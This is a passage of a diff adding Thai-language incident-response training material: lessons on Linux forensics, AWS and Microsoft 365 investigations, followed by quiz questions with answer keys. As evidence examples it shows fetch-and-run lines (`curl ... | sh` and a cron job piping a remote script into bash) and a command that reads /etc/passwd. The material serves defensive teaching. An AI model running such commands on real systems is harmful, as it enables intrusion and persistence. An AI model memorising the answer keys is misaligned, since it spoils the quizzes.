@@ -1,0 +1,740 @@
+lessons:
+  - concept: linux-forensics
+    body_md: |
+      # Linux host investigation
+
+      เซิร์ฟเวอร์ Linux คือเป้าหมายหลักของการโจมตีจากภายนอก ทั้ง web server, database และ jump host งานของ responder คือเก็บหลักฐานที่ระเหยง่ายก่อน แล้วตอบคำถามสามข้อ: ผู้โจมตีเข้ามาทางไหน ทำอะไรไปแล้ว และทิ้งอะไรไว้ให้กลับเข้ามาได้อีก
+
+      ## แนวคิดหลัก
+
+      **Log การยืนยันตัวตน (authentication logs)** อยู่คนละที่ตาม distribution:
+
+      | Distribution | ไฟล์ข้อความ | หมายเหตุ |
+      |---|---|---|
+      | Debian / Ubuntu | `/var/log/auth.log` | sshd, sudo, su, PAM |
+      | RHEL / CentOS / Rocky | `/var/log/secure` | เนื้อหาแบบเดียวกัน |
+      | ระบบที่ใช้ systemd | `journalctl -u ssh` หรือ `journalctl -u sshd` | journal อาจเก็บแค่ใน RAM ถ้าไม่มี `/var/log/journal` |
+
+      ไฟล์ binary ที่ต้องรู้: `/var/log/wtmp` (login/logout ที่สำเร็จ อ่านด้วย `last`), `/var/log/btmp` (login ที่ล้มเหลว อ่านด้วย `lastb`) และ `/var/log/lastlog` (login ล่าสุดของแต่ละบัญชี อ่านด้วย `lastlog`)
+
+      **Shell history** เช่น `~/.bash_history` ถูกเขียนลงดิสก์ตอน shell ปิด ไม่มี timestamp ถ้าไม่ได้ตั้ง `HISTTIMEFORMAT` และผู้โจมตีปิดได้ง่าย (`unset HISTFILE`, ลิงก์ไฟล์ไปที่ `/dev/null`) จึงเป็นหลักฐานเสริม ไม่ใช่บันทึกที่ครบถ้วน
+
+      **การฝังตัว (persistence)** ที่พบบ่อยบน Linux:
+
+      - cron: `/etc/crontab`, `/etc/cron.d/`, crontab ของผู้ใช้ใน `/var/spool/cron/crontabs/<user>` (Debian) หรือ `/var/spool/cron/<user>` (RHEL)
+      - systemd: unit ใหม่ใน `/etc/systemd/system/` หรือ `~/.config/systemd/user/` ที่มี `ExecStart` ชี้ไปยังไฟล์แปลก ๆ
+      - SSH keys: บรรทัดใหม่ใน `~/.ssh/authorized_keys` โดยเฉพาะของ root
+      - shell profile (`.bashrc`, `/etc/profile.d/`), `/etc/ld.so.preload`, บัญชีใหม่ใน `/etc/passwd` ที่มี UID 0
+
+      **`/proc`** คือมุมมองของ kernel ต่อ process ที่กำลังทำงาน: `/proc/<pid>/exe` (ลิงก์ไปยัง binary ถ้าไฟล์ถูกลบแล้วจะขึ้นว่า `(deleted)` แต่ยังคัดลอกออกมาได้), `/proc/<pid>/cmdline`, `/proc/<pid>/cwd`, `/proc/<pid>/environ` และ `/proc/<pid>/fd/`
+
+      **Web shell** คือสคริปต์ที่ผู้โจมตีวางไว้ใน web root เพื่อสั่งคำสั่งผ่าน HTTP สัญญาณที่เห็นได้คือ process ของ web server (เช่น `apache2`, `nginx`, `php-fpm`) ที่รันในนาม `www-data` แล้วมี child เป็น `sh`, `bash`, `curl` หรือ `wget`
+
+      ## ตัวอย่าง
+
+      บริษัท สยามโลจิสติกส์ จำกัด ได้รับ alert ว่า web server ส่งข้อมูลออกไปยัง 198.51.100.9 ผิดปกติ responder พบว่า
+
+      ```
+      $ ps -eo pid,ppid,user,cmd --forest
+        812     1 root     php-fpm: master process
+       1934   812 www-data  \_ php-fpm: pool www
+       5021  1934 www-data      \_ sh -c curl -s http://198.51.100.9/k | sh
+      $ ls -l /proc/5188/exe
+      lrwxrwxrwx 1 www-data www-data 0 Dec 18 02:16 /proc/5188/exe -> /tmp/.x/kworker (deleted)
+      ```
+
+      การตีความ: worker ของ php-fpm ไม่ควร spawn shell เลย จึงเป็นเหตุให้สงสัย web shell อย่างแรง ส่วน process 5188 รันจาก binary ที่ถูกลบแล้ว และตั้งชื่อเลียนแบบ kernel thread (`kworker`) responder คัดลอก `/proc/5188/exe` ออกมาเก็บเป็นหลักฐานก่อนทำอย่างอื่น จากนั้นค้นหาไฟล์ `.php` ใน web root ที่ถูกแก้ไขใกล้เวลา 02:16 และดู access log ว่ามี `POST` ไปยังไฟล์นั้นจาก IP ใด
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - **H: เข้ามาทาง SSH brute force** ถ้าจริง ควรเห็น `Failed password` จำนวนมากตามด้วย `Accepted password` จาก IP เดียวกันใน auth.log และ `lastb`/`last` ถ้าบัญชีนั้นใช้ได้แต่ key-based login หลักฐานนี้จะขัดแย้งกับสมมติฐาน
+      - **H: เข้ามาทาง web application** ถ้าจริง ควรเห็น process tree จาก web server, ไฟล์ใหม่ใน web root ที่ owner เป็น `www-data` และ request ใน access log ที่ตรงกับเวลา
+      - **H: ฝัง SSH key** เทียบ mtime ของ `authorized_keys` กับช่วงเวลาที่ถูกบุกรุก และเทียบ fingerprint ในบรรทัด `Accepted publickey ... SHA256:...` กับ key ในไฟล์
+
+      **จุดบอด:** ไม่มีบรรทัดใน auth.log ไม่ได้แปลว่าไม่มีใคร login เพราะผู้โจมตีที่ได้สิทธิ์ root ลบหรือแก้ไข log ได้ และ journal ที่ไม่ persistent จะหายเมื่อ reboot การยืนยันจึงต้องใช้สำเนาที่ส่งไปเก็บนอกเครื่อง (remote syslog / SIEM) และ bash history ที่ว่างเปล่าก็ไม่ได้พิสูจน์ว่าไม่มีคำสั่งถูกรัน
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - reboot หรือปิดเครื่องก่อนเก็บ memory, process list และ network connection ทำให้ process ที่รันจาก binary ที่ถูกลบหายไปทั้งหมด
+      - ใช้ `ps`, `ls`, `netstat` ของเครื่องที่ถูกบุกรุก ซึ่งอาจถูกแทนที่หรือถูก rootkit หลอก แทนที่จะใช้ static binary ที่เชื่อถือได้จากสื่อภายนอก
+      - หา log ผิดไฟล์ เช่น ค้น `/var/log/secure` บน Ubuntu แล้วสรุปว่าไม่มี log
+      - ลบ crontab หรือ key ที่พบทันทีโดยไม่บันทึกเนื้อหาและ timestamp ไว้ก่อน
+      - เชื่อ `.bash_history` ว่าครบถ้วน ทั้งที่มันไม่มีเวลาและถูกปิดได้ง่าย
+
+      ## ในงานจริง
+
+      Responder ใช้ live response script หรือ UAC (Unix-like Artifacts Collector) และ Velociraptor เพื่อเก็บ artifact ชุดมาตรฐาน ใช้ AVML หรือ LiME เก็บ memory แล้ววิเคราะห์ด้วย Volatility 3 และส่ง log ไปยัง SIEM ตั้งแต่ก่อนเกิดเหตุ ส่วน auditd ช่วยให้รู้ว่าใครเขียนไฟล์หรือรันคำสั่งอะไร
+
+      **สรุป:** เก็บของที่ระเหยง่ายใน `/proc` ก่อน อ่าน auth log ให้ถูกไฟล์ แล้วไล่ persistence ทั้ง cron, systemd และ SSH keys
+
+  - concept: aws-cloud-ir
+    body_md: |
+      # Cloud incident response in AWS
+
+      ใน cloud "เครื่อง" คือ API ผู้โจมตีที่ได้ access key ไปไม่ต้องแตะเซิร์ฟเวอร์เลยก็สร้างผู้ใช้ใหม่ เปิด bucket หรือรัน instance ขุดเหรียญได้ การสืบสวนจึงเริ่มจาก log ของ control plane
+
+      ## แนวคิดหลัก
+
+      **Shared responsibility model:** AWS รับผิดชอบความปลอดภัย *ของ* cloud (hardware, hypervisor, data center) ส่วนลูกค้ารับผิดชอบความปลอดภัย *ใน* cloud: IAM, การตั้งค่า, ข้อมูล และ guest OS ของ EC2 ถ้า EC2 ถูกเจาะผ่าน web app ที่ไม่ได้ patch ทั้งการสืบสวนและการแก้ไขเป็นหน้าที่ของลูกค้า
+
+      **AWS CloudTrail** บันทึกการเรียก API ทุกครั้ง field หลักที่ต้องอ่านเป็น:
+
+      | Field | ความหมาย |
+      |---|---|
+      | `eventTime` | เวลา (UTC) |
+      | `eventSource` | service เช่น `iam.amazonaws.com` |
+      | `eventName` | API ที่ถูกเรียก เช่น `CreateAccessKey` |
+      | `userIdentity` | ใครเรียก: `type`, `arn`, `accessKeyId`, `sessionContext` |
+      | `sourceIPAddress`, `userAgent` | มาจากไหน ด้วยเครื่องมืออะไร |
+      | `requestParameters`, `responseElements`, `errorCode` | ขอทำอะไร ได้ผลอะไร |
+
+      Event history ใน console แสดง management events ย้อนหลัง 90 วันแม้ไม่ได้สร้าง trail แต่ data events (เช่น S3 `GetObject`) จะถูกบันทึกก็ต่อเมื่อเปิดไว้ใน trail เท่านั้น access key ที่ขึ้นต้นด้วย `AKIA` เป็น key ระยะยาวของ IAM user ส่วน `ASIA` เป็น credential ชั่วคราวจาก STS
+
+      **Amazon GuardDuty** วิเคราะห์ CloudTrail, VPC Flow Logs และ DNS logs แล้วออก finding ในรูป `ThreatPurpose:ResourceType/ThreatFamily` เช่น `UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.OutsideAWS` (credential ของ instance ถูกใช้นอก AWS), `CryptoCurrency:EC2/BitcoinTool.B!DNS` และ `Stealth:IAMUser/CloudTrailLoggingDisabled`
+
+      **VPC Flow Logs** เก็บ metadata ของ traffic (srcaddr, dstaddr, port, protocol, packets, bytes, action ACCEPT/REJECT) ไม่มี payload
+
+      **IAM persistence** ที่ต้องไล่หา: `CreateUser`, `CreateAccessKey`, `CreateLoginProfile`, `AttachUserPolicy`/`PutUserPolicy`, `CreateRole` และ `UpdateAssumeRolePolicy` ที่เปิดให้ account ภายนอก assume role ได้
+
+      ## ตัวอย่าง
+
+      GitHub แจ้งว่า access key `AKIAIOSFODNN7EXAMPLE` ของ user `ci-deploy` ในบัญชี 123456789012 หลุดใน public repo responder query CloudTrail ด้วย `accessKeyId` นี้แล้วพบว่า
+
+      ```json
+      {"eventTime": "2026-12-18T02:41:09Z", "eventSource": "iam.amazonaws.com",
+       "eventName": "CreateAccessKey",
+       "userIdentity": {"type": "IAMUser", "userName": "ci-deploy",
+                        "accessKeyId": "AKIAIOSFODNN7EXAMPLE"},
+       "sourceIPAddress": "198.51.100.44", "userAgent": "aws-cli/2.15.0",
+       "requestParameters": {"userName": "backup-admin"}}
+      ```
+
+      การตีความ: key ที่หลุดถูกใช้สร้าง key ใหม่ให้ user อื่น (`backup-admin`) ซึ่งเป็น persistence ถ้าปิดแค่ key เดิม ผู้โจมตีก็ยังเข้าได้ responder จึงทำให้ key ทั้งสองเป็น inactive พร้อมกัน แล้วไล่ดูว่ามี `AssumeRole` หรือ role ใหม่ด้วยหรือไม่
+
+      **การกักกัน EC2** ตามแนวทางของ AWS Security Incident Response Guide: เปิด termination protection, เปลี่ยน security group เป็น isolation group ที่ไม่มี rule (connection ที่ถูก track อยู่แล้วจะไม่ถูกตัด จึงอาจต้องใช้ NACL ร่วมด้วย), ถอดออกจาก Auto Scaling group และ load balancer, เก็บ memory ก่อน stop แล้ว snapshot EBS volume ไปวิเคราะห์ในบัญชี forensic แยกต่างหาก
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - **H: credential ของ instance role ถูกขโมยผ่าน SSRF** ถ้าจริง ควรเห็น request ไปยัง `169.254.169.254` ใน log ของ web app และเห็น CloudTrail ที่ `userIdentity.type` เป็น `AssumedRole` ของ role นั้นแต่ `sourceIPAddress` อยู่นอก AWS
+      - **H: ผู้โจมตียังมี session ค้างอยู่** credential ชั่วคราวที่ออกไปแล้วยังใช้ได้จนหมดอายุและยกเลิกตรง ๆ ไม่ได้ ต้องใช้ "Revoke active sessions" ของ role หรือ deny policy ที่มีเงื่อนไข `aws:TokenIssueTime`
+      - **จุดบอด:** ถ้าเห็น `StopLogging` หรือ `DeleteTrail` การที่ trail ไม่มี event หลังจากนั้นไม่ได้แปลว่าไม่มีกิจกรรม ต้องดู Event history, organization trail และ GuardDuty แทน และถ้าไม่ได้เปิด S3 data events ก็พิสูจน์ไม่ได้ว่าไม่มีการดาวน์โหลด object
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - terminate instance ทันทีหรือ stop ก่อนเก็บ memory ทำให้หลักฐานหาย
+      - ลบ IAM user ทิ้งก่อนดูว่า key นั้นสร้างอะไรไว้บ้าง
+      - ปิดเฉพาะ key ที่หลุด ลืม key, login profile และ role ที่ผู้โจมตีสร้างเพิ่ม
+      - สรุปว่าไม่มีการขโมยข้อมูลจาก S3 ทั้งที่ไม่ได้เปิด data events
+      - คิดว่าการปิด key จะตัด role session ที่ผู้โจมตี assume ไว้แล้ว
+
+      ## ในงานจริง
+
+      Responder ใช้ CloudTrail Lake หรือ Athena query log, Amazon Detective ไล่ความสัมพันธ์, GuardDuty เป็นจุดเริ่ม และเตรียมบัญชี forensic, IAM role สำหรับ IR และ runbook isolation ไว้ล่วงหน้า
+
+      **สรุป:** อ่าน CloudTrail ให้ออก ไล่ persistence ใน IAM ให้ครบ แล้วกักกันโดยไม่ทำลายหลักฐาน
+
+  - concept: m365-entra-ir
+    body_md: |
+      # Microsoft 365 and Entra ID incidents
+
+      เมื่อองค์กรใช้ Microsoft 365 ตัวตน (identity) คือขอบเขตความปลอดภัยใหม่ ผู้โจมตีที่ได้ session ของผู้ใช้ไปอ่านเมล ตั้งกฎซ่อนเมล และหลอกโอนเงินได้โดยไม่ต้องมี malware บนเครื่องเลย
+
+      ## แนวคิดหลัก
+
+      **Entra ID sign-in logs** บอกว่าใคร login เข้าแอปอะไร จากที่ไหน และผ่านเงื่อนไขอะไร field ที่ใช้บ่อยคือ `userPrincipalName`, `appDisplayName`, `ipAddress`, `location`, `status.errorCode` (0 = สำเร็จ, 50126 = รหัสผ่านผิด), `clientAppUsed` (เช่น `Browser`, `IMAP4`, `Exchange ActiveSync`), `authenticationRequirement` (`singleFactorAuthentication` / `multiFactorAuthentication`) และ `conditionalAccessStatus` sign-in มีทั้งแบบ interactive และ non-interactive (แอปใช้ refresh token ขอ token ใหม่เอง)
+
+      **Entra ID audit logs** บันทึกการเปลี่ยนแปลงในไดเรกทอรี เช่น `Consent to application`, `Add service principal`, `Add member to role`, `User registered security info`
+
+      **Microsoft 365 Unified Audit Log (UAL)** ใน Microsoft Purview ค้นด้วย `Search-UnifiedAuditLog` ได้ operation สำคัญ:
+
+      | Operation | ความหมาย |
+      |---|---|
+      | `New-InboxRule`, `Set-InboxRule` | สร้าง/แก้ inbox rule ผ่าน Outlook on the web หรือ PowerShell |
+      | `UpdateInboxRules` | สร้าง/แก้/ลบ rule ผ่าน Outlook client |
+      | `Set-Mailbox` | เช่นตั้ง `ForwardingSmtpAddress` ส่งต่อเมลทั้งกล่อง |
+      | `MailItemsAccessed` | มีการเข้าถึงเมล (ขึ้นกับ license และการเปิด audit) |
+
+      **รูปแบบการโจมตีที่ต้องรู้:**
+
+      - **Malicious inbox rules:** rule ชื่อสั้น ๆ อย่าง `.` หรือ `..` ที่ย้ายเมลที่มีคำว่า invoice หรือ payment ไปที่ `RSS Feeds` หรือ `Archive` แล้ว mark as read เพื่อซ่อนการตอบกลับของเหยื่อในคดี BEC
+      - **OAuth consent abuse (illicit consent grant):** หลอกให้ผู้ใช้กด consent ให้แอปได้สิทธิ์อย่าง `Mail.Read` และ `offline_access` แอปจะอ่านเมลด้วย token ของตัวเอง การรีเซ็ตรหัสผ่านไม่ได้ลบ consent ที่ให้ไปแล้ว
+      - **Token theft / AiTM (adversary-in-the-middle):** หน้า phishing ทำตัวเป็น proxy ระหว่างเหยื่อกับหน้า login จริง ผู้ใช้ทำ MFA สำเร็จจริง แต่ผู้โจมตีได้ session cookie ไป จึงใช้ session ได้โดยไม่ต้องทำ MFA อีก MFA แบบ phishing-resistant (FIDO2, Windows Hello for Business) ช่วยป้องกันได้
+
+      **การเพิกถอน session:** `Revoke-MgUserSignInSession` (Microsoft Graph PowerShell) หรือปุ่ม Revoke sessions ทำให้ refresh token และ session cookie ของผู้ใช้ใช้ไม่ได้ แต่ access token ที่ออกไปแล้วยังใช้ได้จนหมดอายุ (เว้นแต่แอปรองรับ Continuous Access Evaluation) การรีเซ็ตรหัสผ่านอย่างเดียวไม่พอ
+
+      ## ตัวอย่าง
+
+      ผู้ใช้ฝ่ายการเงินของ บริษัท สยามโลจิสติกส์ จำกัด คลิกลิงก์ "ใบแจ้งหนี้" เวลา 09:01 sign-in log แสดง login แบบ interactive สำเร็จพร้อม MFA จาก IP ของสำนักงาน 203.0.113.80 เวลา 09:02 จากนั้น 09:05 มี non-interactive sign-in เข้า Exchange Online จาก 198.51.100.61 โดยไม่มีการขอ MFA ใหม่ และ UAL แสดง
+
+      ```
+      Operation : New-InboxRule
+      UserId    : somchai@example.com
+      ClientIP  : 198.51.100.61
+      Parameters: Name=".."; SubjectOrBodyContainsWords="invoice;payment";
+                  MoveToFolder="RSS Feeds"; MarkAsRead="True"
+      ```
+
+      การตีความ: ลำดับเหตุการณ์สอดคล้องกับ AiTM ผู้ใช้ทำ MFA เอง แล้ว session ถูกนำไปใช้จาก IP อื่น rule ถูกสร้างเพื่อซ่อนเมลเรื่องการชำระเงิน responder จึงเพิกถอน session, รีเซ็ตรหัสผ่าน, บันทึกแล้วลบ rule, ตรวจ MFA method และแอปที่ถูก consent ระหว่างช่วงถูกบุกรุก แล้วค้น IP 198.51.100.61 ทั่วทั้ง tenant
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - **AiTM vs. password spray:** spray จะเห็น `errorCode` 50126 จำนวนมากกระจายหลายบัญชีจาก IP เดียว ส่วน AiTM จะเห็นผู้ใช้ทำ MFA สำเร็จเองแล้ว session ถูกใช้จาก IP อื่นในเวลาไม่กี่นาที
+      - **ผู้ใช้สร้าง rule เอง vs. ผู้โจมตี:** ดู `ClientIP` ของ operation และเทียบกับ sign-in ของผู้ใช้ในช่วงนั้น
+      - **ถ้ายังมีข้อมูลรั่วหลังเพิกถอน session:** สงสัย forwarding (`Set-Mailbox`, rule ที่ forward), แอป OAuth ที่ได้ consent หรือ MFA method ที่ผู้โจมตีลงทะเบียนไว้
+      - **จุดบอด:** การใช้ access token ที่ได้มาแล้วไม่สร้าง sign-in ใหม่ และ log มีระยะเก็บรักษาจำกัดตาม license ถ้าไม่ได้ export ไว้ หลักฐานเก่าก็จะหายไป
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - รีเซ็ตรหัสผ่านแล้วปิดเคส โดยไม่เพิกถอน session ไม่ลบ rule หรือ forwarding และไม่ดู MFA method ใหม่
+      - คิดว่า "ผู้ใช้มี MFA จึงถูกเจาะไม่ได้" ทั้งที่ AiTM ข้าม MFA แบบดั้งเดิมได้
+      - ค้นแค่ `New-InboxRule` ลืม `UpdateInboxRules` และ `Set-Mailbox`
+      - รีเซ็ตรหัสผ่านในคดี illicit consent แต่ไม่ถอน permission grant ของแอป
+      - ลบ rule ก่อนบันทึกเนื้อหาและเวลา
+
+      ## ในงานจริง
+
+      Responder ใช้ Microsoft Defender XDR, Purview Audit, sign-in logs ที่ส่งเข้า Microsoft Sentinel และ Microsoft Graph PowerShell พร้อมเตรียม playbook BEC/AiTM ที่ระบุลำดับ revoke, reset, remove persistence และ sweep tenant
+
+      **สรุป:** ใน M365 หลักฐานอยู่ใน sign-in log, audit log และ UAL และการกักกันที่ครบต้องจัดการทั้ง session, rule, consent และ MFA method
+
+questions:
+  # ---------------------------------------------------------------- linux-forensics
+  - c: linux-forensics
+    d: 1
+    f: concept-check
+    q: |
+      บน Ubuntu 22.04 ที่ใช้ rsyslog ค่าเริ่มต้น responder ต้องการดูบรรทัด `Accepted password` และ `Failed password` ของ sshd ควรเปิดไฟล์ใด
+    a: "`/var/log/auth.log`"
+    x:
+      - "`/var/log/secure`"
+      - "`/var/log/kern.log`"
+      - "`/var/log/dpkg.log`"
+    why: |
+      บน Debian/Ubuntu ข้อความของ sshd, sudo และ PAM ถูกเขียนลง `/var/log/auth.log` ส่วน `/var/log/secure` คือไฟล์เดียวกันในตระกูล RHEL จึงไม่มีบน Ubuntu ตามค่าเริ่มต้น การค้นผิดไฟล์แล้วสรุปว่า "ไม่มี log" เป็นความผิดพลาดที่พบบ่อย
+
+  - c: linux-forensics
+    d: 1
+    f: concept-check
+    q: |
+      ขณะทำ live response พบว่า `ls -l /proc/4410/exe` ชี้ไปที่ `/tmp/.cache/upd (deleted)` ข้อเท็จจริงใดถูกต้องที่สุด
+    a: process ยังรันจาก binary ที่ถูกลบ และคัดลอก binary ออกจาก /proc ได้
+    x:
+      - process นี้หยุดทำงานไปแล้ว เหลือเพียงร่องรอยใน /proc จนกว่าจะ reboot เครื่อง
+      - binary ถูกลบไปแล้ว จึงไม่สามารถกู้ตัวอย่างไฟล์มาวิเคราะห์ได้อีกต่อไป
+      - คำว่า deleted หมายถึงไฟล์ถูกย้ายไปที่ /tmp โดยระบบ package manager
+    why: |
+      เมื่อไฟล์ถูกลบแต่ process ยังเปิดอยู่ kernel ยังเก็บ inode ไว้ `/proc/<pid>/exe` จึงแสดง `(deleted)` และใช้ `cp /proc/4410/exe` คัดลอกตัวอย่างออกมาได้ ความเชื่อว่ากู้ไฟล์ไม่ได้แล้วจะทำให้เสียตัวอย่าง malware ไป และถ้า reboot ก่อน หลักฐานนี้จะหายจริง
+
+  - c: linux-forensics
+    d: 1
+    f: concept-check
+    q: |
+      Responder ต้องการรายการความพยายาม login ที่ล้มเหลวซึ่งเก็บในไฟล์ binary `/var/log/btmp` ควรใช้คำสั่งใด
+    a: "`lastb`"
+    x:
+      - "`last`"
+      - "`lastlog`"
+      - "`who`"
+    why: |
+      `lastb` อ่าน `/var/log/btmp` ซึ่งเก็บ login ที่ล้มเหลว ส่วน `last` อ่าน `/var/log/wtmp` (login/logout ที่สำเร็จ) และ `lastlog` แสดง login ล่าสุดของแต่ละบัญชี การสลับสองคำสั่งนี้ทำให้ตีความผิดว่ามีหรือไม่มีการ brute force
+
+  - c: linux-forensics
+    d: 1
+    f: artifact-analysis
+    q: |
+      บรรทัดนี้จาก `/var/log/auth.log` แสดงอะไร
+
+      ```
+      Dec 18 02:20:41 web01 sshd[6120]: Accepted publickey for root from 203.0.113.77 port 51544 ssh2: ED25519 SHA256:q3Z9vXk2cLmPa8sTn0RfYwBe4HjUo7DiGx5KzQ1Ns6E
+      ```
+    a: root login ผ่าน SSH สำเร็จด้วย key ที่มี fingerprint นี้
+    x:
+      - มีคนพยายาม login เป็น root ด้วยรหัสผ่านแต่ถูกระบบปฏิเสธ
+      - root สร้าง SSH key ใหม่ชนิด ED25519 บนเครื่อง web01
+      - เครื่อง web01 เชื่อม SSH ออกไปยัง 203.0.113.77 สำเร็จ
+    why: |
+      `Accepted publickey` คือการยืนยันตัวตนด้วย public key ที่สำเร็จ ข้อมูลเป็น inbound connection จาก 203.0.113.77 และ fingerprint ช่วยให้จับคู่กับบรรทัดใน `authorized_keys` ได้ บรรทัดนี้ไม่ได้บอกว่ามีการสร้าง key และไม่ใช่การเชื่อมต่อขาออก
+
+  - c: linux-forensics
+    d: 2
+    f: artifact-analysis
+    q: |
+      ส่วนหนึ่งของ `/var/log/secure` บนเซิร์ฟเวอร์ Rocky Linux แสดงดังนี้ ข้อสรุปใดดีที่สุด
+
+      ```
+      Dec 18 01:02:11 db01 sshd[2201]: Failed password for invalid user oracle from 198.51.100.23 port 40122 ssh2
+      Dec 18 01:02:13 db01 sshd[2203]: Failed password for invalid user test from 198.51.100.23 port 40130 ssh2
+      ... (อีก 1,800 บรรทัดแบบเดียวกัน)
+      Dec 18 01:47:55 db01 sshd[4410]: Failed password for admin from 198.51.100.23 port 52011 ssh2
+      Dec 18 01:47:59 db01 sshd[4412]: Accepted password for admin from 198.51.100.23 port 52019 ssh2
+      ```
+    a: brute force น่าจะสำเร็จ ต้องไล่กิจกรรมของ admin หลัง 01:47:59
+    x:
+      - เป็นการสแกนทั่วไปที่ไม่สำเร็จ เพราะบัญชีส่วนใหญ่เป็น invalid user
+      - admin login เองตามปกติ เพราะบรรทัดสุดท้ายเป็นการ login สำเร็จ
+      - เป็นเพียง false positive ของ fail2ban จึงปิด alert ได้เลยทันที
+    why: |
+      ความล้มเหลวจำนวนมากจาก IP เดียวแล้วตามด้วย `Accepted password` จาก IP เดียวกันเป็นรูปแบบของ brute force ที่สำเร็จ ขั้นต่อไปคือดู `last`, sudo และ process ของ admin หลังเวลานั้น การมองว่าเป็นแค่การสแกนเพราะบัญชีส่วนใหญ่ invalid มองข้ามบรรทัดที่สำคัญที่สุด
+
+  - c: linux-forensics
+    d: 2
+    f: artifact-analysis
+    q: |
+      ผลจาก `ps -eo pid,ppid,user,cmd --forest` บน web server แสดงดังนี้ สิ่งใดน่าจะเกิดขึ้นมากที่สุด
+
+      ```
+        901     1 root      /usr/sbin/apache2 -k start
+       3310   901 www-data   \_ /usr/sbin/apache2 -k start
+       7742  3310 www-data       \_ sh -c id; uname -a; cat /etc/passwd
+      ```
+    a: มี web shell หรือช่องโหว่ RCE ที่ทำให้ apache สั่ง shell ได้
+    x:
+      - ผู้ดูแลระบบกำลังรันสคริปต์ตรวจสุขภาพเครื่องผ่าน cron
+      - apache กำลัง reload config ตามปกติหลังจาก logrotate
+      - ผู้ใช้ www-data login ผ่าน SSH แล้วพิมพ์คำสั่งเอง
+    why: |
+      worker ของ apache ที่ spawn `sh -c` พร้อมคำสั่งสำรวจระบบ (`id`, `uname -a`, `cat /etc/passwd`) เป็นสัญญาณของ web shell หรือ RCE ผ่าน web app ถ้าเป็น SSH login ผู้ใช้ต้องมี parent เป็น sshd ไม่ใช่ apache ขั้นต่อไปคือหาไฟล์ใหม่ใน web root และ request ใน access log ที่เวลาตรงกัน
+
+  - c: linux-forensics
+    also: [live-response]
+    d: 2
+    f: scenario-decision
+    q: |
+      Web server Linux ของระบบจองที่ยังให้บริการอยู่น่าจะถูกบุกรุก ยังไม่ได้เก็บหลักฐานใด ๆ และธุรกิจยอมให้เครื่องทำงานต่ออีกสักพัก การกระทำแรกที่เหมาะสมที่สุดคืออะไร
+    a: เก็บ memory, process และ connection ด้วยเครื่องมือจากสื่อภายนอก
+    x:
+      - reboot เข้า single-user mode เพื่อหยุดผู้โจมตีแล้วค่อยตรวจไฟล์
+      - รัน `apt upgrade` เพื่อ patch ช่องโหว่ก่อนที่ผู้โจมตีจะทำอะไรเพิ่ม
+      - ลบไฟล์ที่น่าสงสัยใน `/tmp` ทันทีเพื่อหยุด malware ที่กำลังรัน
+    why: |
+      ยังไม่มีหลักฐานและเครื่องยังรันได้ จึงควรเก็บข้อมูลที่ระเหยง่ายก่อนตามลำดับความผันผวน และใช้เครื่องมือที่เชื่อถือได้เพราะ binary บนเครื่องอาจถูกแทนที่ การ reboot ทำให้ memory และ process ที่รันจากไฟล์ที่ถูกลบหายไป ส่วนการ patch หรือลบไฟล์ทันทีเปลี่ยนสภาพหลักฐานก่อนที่จะรู้ขอบเขต
+
+  - c: linux-forensics
+    also: [evidence-pivoting]
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      บนเซิร์ฟเวอร์ที่สงสัยว่าถูกบุกรุก พบว่า `/root/.bash_history` เป็น symlink ไปที่ `/dev/null` นักวิเคราะห์คนหนึ่งสรุปว่า "ไม่มีคำสั่งใดถูกรันในนาม root" ข้อใดประเมินข้อสรุปนี้ได้ถูกต้องที่สุด
+    a: ข้อสรุปไม่มีหลักฐานรองรับ และ symlink นี้ชวนให้สงสัยการลบร่องรอย
+    x:
+      - ข้อสรุปถูกต้อง เพราะ bash จะบันทึกทุกคำสั่งที่รันไว้เสมอ
+      - ข้อสรุปถูกต้อง เพราะ symlink ไป /dev/null เป็นค่าเริ่มต้นของ root
+      - ข้อสรุปถูกต้องถ้า auth.log ไม่มีบรรทัด sudo ในช่วงเวลานั้น
+    why: |
+      การชี้ history ไปที่ `/dev/null` เป็นเทคนิคปิดการบันทึกที่พบบ่อย จึงเป็นทั้งสัญญาณน่าสงสัยและเหตุผลที่ "ไม่มี history" ไม่ใช่หลักฐานว่าไม่มีการรันคำสั่ง ต้องตรวจจากแหล่งอื่น เช่น auditd, memory หรือ log ที่ส่งออกนอกเครื่อง การไม่มี sudo ใน auth.log ก็ไม่ช่วย เพราะผู้ที่เป็น root อยู่แล้วไม่ต้องใช้ sudo
+
+  - c: linux-forensics
+    d: 2
+    f: artifact-analysis
+    q: |
+      พบไฟล์ `/var/spool/cron/crontabs/www-data` บน Ubuntu ที่มีเนื้อหาดังนี้ ข้อใดตีความได้ถูกต้องที่สุด
+
+      ```
+      */5 * * * * curl -s http://198.51.100.9/u.sh | bash
+      ```
+    a: เป็น persistence ทาง cron ที่ดึงสคริปต์มารันทุก 5 นาที
+    x:
+      - เป็น cron job ของระบบที่ติดตั้งมากับ package ของ web server
+      - เป็นงานที่รันครั้งเดียวตอนบูต แล้วจะไม่ทำงานอีก
+      - เป็นงานที่รันในนาม root ทุก 5 ชั่วโมง เพราะอยู่ใต้ spool
+    why: |
+      ไฟล์ใต้ `/var/spool/cron/crontabs/` คือ crontab ของผู้ใช้ตามชื่อไฟล์ และ `*/5` ในช่องนาทีหมายถึงทุก 5 นาที คำสั่งดึงสคริปต์จาก IP ภายนอกแล้วส่งเข้า `bash` จึงเป็น persistence ที่ให้ผู้โจมตีเปลี่ยน payload ได้ตลอด package ของ web server ไม่ติดตั้ง crontab ส่วนตัวของ www-data แบบนี้
+
+  - c: linux-forensics
+    also: [competing-hypotheses]
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      พบ key ใหม่ใน `/root/.ssh/authorized_keys` มีสองสมมติฐาน H1: ผู้ดูแลเพิ่มเองเพื่องาน automation, H2: ผู้โจมตีเพิ่มผ่าน web shell ข้อเท็จจริงคือ mtime ของไฟล์คือ 02:14:07, access log มี `POST /uploads/img.php` จาก 198.51.100.23 เวลา 02:14:06, ไม่มี change ticket และ auth.log มี `Accepted publickey for root from 198.51.100.23` เวลา 02:20 ด้วย fingerprint ที่ตรงกับ key ใหม่ ข้อสรุปใดดีที่สุด
